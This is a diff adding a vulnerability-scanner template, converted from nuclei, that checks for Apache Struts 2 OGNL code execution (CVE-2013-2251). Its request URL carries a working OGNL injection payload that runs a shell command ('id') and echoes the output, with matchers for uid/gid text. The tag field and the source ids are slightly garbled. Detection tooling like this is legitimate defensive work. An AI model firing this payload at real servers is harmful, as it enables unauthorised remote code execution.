@@ -1,0 +1,72 @@
+Id:
+VulnIde: 'vuln-Tss-16082'
+Name: 'Apache Struts 2 - DefaultActionMapper Prefixes OGNL Code Execution'
+CVEId: 'CVE-2013-2251'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/index.action?redirectAction:${%23a%3d(new%20java.lang.ProcessBuilder(new%20java.lang.String[]{''sh'',''-c'',''id''})).start(),%23b%3d%23a.getInputStream(),%23c%3dnew%20java.io.InputStreamReader(%23b),%23d%3dnew%20java.io.BufferedReader(%23c),%23e%3dnew%20char[50000],%23d.read(%23e),%23matt%3d%23context.get(%27com.opensymphony.xwork2.dispatcher.HttpServletResponse%27),%23matt.getWriter().println(%23e),%23matt.getWriter().flush(),%23matt.getWriter().close()}'
+    Headers: |-
+      Accept: */*
+      Accept-Language: en
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+      400
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: |-
+      ((u|g)id|groups)=[0-9]{1,4}\([a-z0-9]+\)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Struts 2 - DefaultActionMapper Prefixes OGNL Code Execution
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-28909），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-28909）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=128909
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Struts 2 - DefaultActionMapper Prefixes OGNL Code Execution
+    Description: |
+      【语料描述】Apache Struts 2 - DefaultActionMapper Prefixes OGNL Code Execution
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-28909），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-28909）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Apache Struts 2 - DefaultActionMapper Prefixes OGNL Code Execution
+    Description: |
+      [Corpus] Apache Struts 2 - DefaultActionMapper Prefixes OGNL Code Execution (xsssql aid-28909). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: c,v,e,,,c,v,e,2.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
